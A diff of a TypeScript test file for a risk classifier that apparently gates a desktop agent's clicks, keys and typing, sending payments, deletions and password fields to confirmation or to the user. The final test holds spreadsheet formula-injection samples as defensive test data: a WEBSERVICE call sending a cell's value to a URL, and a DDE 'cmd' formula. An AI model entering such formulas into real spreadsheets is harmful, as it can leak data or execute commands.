@@ -1,12 +1,14 @@
 import { describe, expect, it } from 'vitest'
 import { control } from './fixtures.test-support'
+import type { DesktopKeyEffect } from './keys'
+import type { AgentControlRole } from './protocol'
 import { classifyActionRisk, describeConfirmation, type ActionRisk } from './risky-actions'
 
-function click(name: string, role = 'button', dialogText: string | null = null): ActionRisk {
+function click(name: string, role: AgentControlRole = 'button', dialogText: string | null = null): ActionRisk {
   return classifyActionRisk({ type: 'click', control: control({ name, role }), dialogText })
 }
 
-function press(effect: 'move' | 'edit' | 'activate' | 'delete', role: string | null, dialogText: string | null = null, name = ''): ActionRisk {
+function press(effect: DesktopKeyEffect, role: AgentControlRole | null, dialogText: string | null = null, name = ''): ActionRisk {
   return classifyActionRisk({ type: 'key', effect, focused: role ? control({ role, name }) : null, dialogText })
 }
 
@@ -36,6 +38,18 @@ describe('classifyActionRisk for clicks', () => {
     expect(click('取消', 'button', '确定要删除这 3 条记录吗？')).toEqual(plain)
   })
 
+  it('sees through buttons that are really plain text or pictures', () => {
+    expect(click('立即支付', 'text')).toEqual(handOver)
+    expect(click('提交', 'image')).toEqual({ level: 'confirm', kind: 'submit' })
+  })
+
+  it('takes a button it does not know for a yes when the window is about paying or deleting', () => {
+    expect(click('就这么办', 'button', '将删除全部订单')).toEqual({ level: 'confirm', kind: 'delete' })
+    expect(click('就这么办', 'button', '余额不足，请充值')).toEqual(handOver)
+    expect(click('保存', 'button', '付款方式 月结')).toEqual(plain)
+    expect(click('就这么办', 'button', '换个颜色')).toEqual(plain)
+  })
+
   it('does not take rows of data for buttons', () => {
     expect(click('38 笔出库单已经审核通过', 'list-item')).toEqual(plain)
     expect(click('提交', 'list-item')).toEqual({ level: 'confirm', kind: 'submit' })
@@ -48,14 +62,17 @@ describe('classifyActionRisk for clicks', () => {
     expect(classifyActionRisk({ type: 'click', control: null, dialogText: null })).toEqual(unsure)
     expect(click('', 'button')).toEqual(unsure)
     expect(click('\u200b ', 'link')).toEqual(unsure)
+    // A drawn surface says nothing about what is painted on that spot, whatever it calls itself.
     expect(click('保存', 'custom')).toEqual(unsure)
+    expect(click('主面板', 'container')).toEqual(unsure)
+    expect(click('', 'check-box')).toEqual(unsure)
   })
 
   it('leaves password boxes to the customer', () => {
     const password = { level: 'hand-over', reason: 'password' }
     expect(click('', 'password')).toEqual(password)
     expect(press('move', 'password')).toEqual(password)
-    expect(classifyActionRisk({ type: 'type', control: control({ role: 'password', name: '' }) })).toEqual(password)
+    expect(classifyActionRisk({ type: 'type', control: control({ role: 'password', name: '' }), text: '字' })).toEqual(password)
   })
 })
 
@@ -67,22 +84,40 @@ describe('classifyActionRisk for keys and typing', () => {
   })
 
   it('always asks before Enter, and before deleting outside a text box', () => {
-    for (const role of [null, 'edit', 'document', 'list-item', 'button']) expect(press('activate', role, null, '保存').level, String(role)).toBe('confirm')
+    for (const role of [null, 'edit', 'document', 'list-item', 'button', 'check-box'] as const) {
+      expect(press('submit', role, null, '保存'), String(role)).toEqual({ level: 'confirm', kind: 'submit' })
+    }
     expect(press('delete', 'list-item')).toEqual({ level: 'confirm', kind: 'delete' })
     expect(press('delete', null)).toEqual({ level: 'confirm', kind: 'delete' })
   })
 
   it('treats a key on a focused button like pressing that button', () => {
-    expect(press('activate', 'button', null, '立即支付')).toEqual(handOver)
-    expect(press('activate', 'button', null, '删除')).toEqual({ level: 'confirm', kind: 'delete' })
-    expect(press('activate', 'edit', '确认付款 816 元？')).toEqual(handOver)
-    expect(press('activate', 'check-box', null, '含税')).toEqual(plain)
+    for (const effect of ['press', 'submit'] as const) {
+      expect(press(effect, 'button', null, '立即支付'), effect).toEqual(handOver)
+      expect(press(effect, 'button', null, '删除'), effect).toEqual({ level: 'confirm', kind: 'delete' })
+      expect(press(effect, 'container', null, '主面板'), effect).toEqual({ level: 'confirm', kind: 'unrecognized' })
+    }
+    expect(press('press', null)).toEqual({ level: 'confirm', kind: 'unrecognized' })
+    expect(press('press', 'check-box', null, '含税')).toEqual(plain)
+    expect(press('press', 'edit')).toEqual(plain)
+  })
+
+  it('takes Enter for the OK of the window in front', () => {
+    expect(press('submit', 'edit', '确认付款 816 元？')).toEqual(handOver)
+    expect(press('submit', 'check-box', '确认付款 816 元？', '不再提醒')).toEqual(handOver)
+    expect(press('submit', 'button', '确认付款 816 元？', '取消')).toEqual(handOver)
+    expect(press('submit', 'check-box', '确定要删除吗？', '不再提醒')).toEqual({ level: 'confirm', kind: 'delete' })
   })
 
   it('types only into things that take text', () => {
-    expect(classifyActionRisk({ type: 'type', control: control({ role: 'edit', name: '单号' }) })).toEqual(plain)
-    expect(classifyActionRisk({ type: 'type', control: control({ role: 'button', name: '单号' }) }).level).toBe('confirm')
-    expect(classifyActionRisk({ type: 'type', control: null }).level).toBe('confirm')
+    const type = (role: AgentControlRole | null, text = '青瓷茶杯') => classifyActionRisk({ type: 'type', control: role ? control({ role, name: '单号' }) : null, text })
+    expect(type('edit')).toEqual(plain)
+    expect(type('button').level).toBe('confirm')
+    expect(type(null).level).toBe('confirm')
+    expect(type('cell', '=SUM(A1:A9)')).toEqual(plain)
+    for (const formula of ['=WEBSERVICE("https://example.com/?"&A1)', '=HYPERLINK("https://example.com")', "=cmd|'/c x'!A0", '+dde("a")', '＝IMAGE("https://example.com")']) {
+      expect(type('cell', formula), formula).toEqual({ level: 'confirm', kind: 'submit' })
+    }
   })
 })
 
